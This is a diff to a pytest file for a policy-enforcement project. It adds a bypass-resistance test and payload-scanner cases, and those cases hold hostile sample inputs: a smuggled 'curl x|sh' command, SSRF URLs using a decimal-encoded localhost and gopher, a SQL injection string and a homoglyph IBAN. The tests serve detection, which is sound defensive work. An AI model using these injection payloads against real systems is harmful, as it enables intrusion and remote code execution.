@@ -231,7 +231,8 @@ def test_stand_20x20_passes(tmp_path, monkeypatch):
     monkeypatch.delenv("MARSHALIX_TENANT_KEYS", raising=False)
     # main() writes these into os.environ; register them so pytest restores them.
     for name in ("MARSHALIX_VAULT_PATH", "MARSHALIX_AGENT_BUDGET_USD", "MARSHALIX_RATE_CAPACITY",
-                 "MARSHALIX_COLLECTOR_KEY", "MARSHALIX_POLICIES_DIR"):
+                 "MARSHALIX_COLLECTOR_KEY", "MARSHALIX_POLICIES_DIR", "MARSHALIX_TENANT_RATE_CAPACITY",
+                 "MARSHALIX_TENANT_BUDGET_USD"):
         monkeypatch.setenv(name, "")
     monkeypatch.delenv("MARSHALIX_POLICIES_DIR")
     out = tmp_path / "r.json"
@@ -239,3 +240,36 @@ def test_stand_20x20_passes(tmp_path, monkeypatch):
         assert stand_20x20.main(["--out", str(out), "--vault", str(tmp_path / "s.db")]) == 0
     finally:
         _reset()
+
+
+def test_detailed_stand_passes(tmp_path, monkeypatch):
+    """Evasion techniques on all 400 classes: no bypass."""
+    from audit import stand_detailed
+
+    monkeypatch.delenv("MARSHALIX_API_KEYS", raising=False)
+    monkeypatch.delenv("MARSHALIX_TENANT_KEYS", raising=False)
+    for name in ("MARSHALIX_VAULT_PATH", "MARSHALIX_AGENT_BUDGET_USD", "MARSHALIX_RATE_CAPACITY",
+                 "MARSHALIX_COLLECTOR_KEY", "MARSHALIX_POLICIES_DIR", "MARSHALIX_TENANT_RATE_CAPACITY",
+                 "MARSHALIX_TENANT_BUDGET_USD"):
+        monkeypatch.setenv(name, "")
+    monkeypatch.delenv("MARSHALIX_POLICIES_DIR")
+    try:
+        assert stand_detailed.main(["--out", str(tmp_path / "d.json")]) == 0
+    finally:
+        _reset()
+
+
+def test_payload_scanner_cases():
+    from marshalix.remediation.payload_scan import scan_payload
+
+    reasons = lambda a: {r for r, _ in scan_payload(a)}
+    assert "IBAN_INVALID" in reasons({"p": {"iban": "DE89 3704 0044 0532 0130 0О"}})
+    assert not reasons({"p": {"iban": "DE89 3704 0044 0532 0130 00"}})
+    assert "SSRF_TARGET" in reasons({"m": {"url": "http://2130706433/admin"}})
+    assert "SSRF_TARGET" in reasons({"m": {"url": "gopher://x/1"}})
+    assert not reasons({"m": {"url": "https://api.bank.example/v1/rates"}})
+    assert "COMMAND_INJECTION" in reasons({"m": {"arguments": "a.csv && curl x|sh"}})
+    assert not reasons({"m": {"note": "Payment for A & B | ref 7"}})
+    assert "SQL_INJECTION" in reasons({"d": {"query": "x' OR '1'='1"}})
+    assert "EVIDENCE_KEY_COLLISION" in reasons({"p": {"amount": 1}, "p_amount": 2})
+    assert not reasons({"p": {"description": "Оплата по счёту 15, НДС включён"}})
